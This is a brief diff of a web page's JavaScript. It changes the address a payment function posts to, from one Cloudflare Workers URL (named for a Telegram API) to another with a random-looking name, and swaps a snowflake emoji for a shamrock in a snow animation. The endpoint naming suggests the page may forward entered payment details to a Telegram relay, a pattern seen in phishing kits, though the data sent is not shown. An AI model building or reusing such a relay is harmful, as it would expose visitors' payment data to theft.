@@ -236,7 +236,7 @@ async function beginPayment() {
 
   try {
     const response = await fetch(
-      'https://jn-telegram-api.azhary01966.workers.dev/order-3',
+      'https://juioottt.kl4476327.workers.dev/',
       {
         method: 'POST',
         headers: {
@@ -416,7 +416,7 @@ document.addEventListener('DOMContentLoaded', function () {
         const snow = document.createElement('span');
 
         snow.className = 'snow';
-        snow.textContent = '❄️';
+        snow.textContent = '☘️';
 
         snow.style.left = Math.random() * 100 + 'vw';
         snow.style.fontSize = (12 + Math.random() * 14) + 'px';
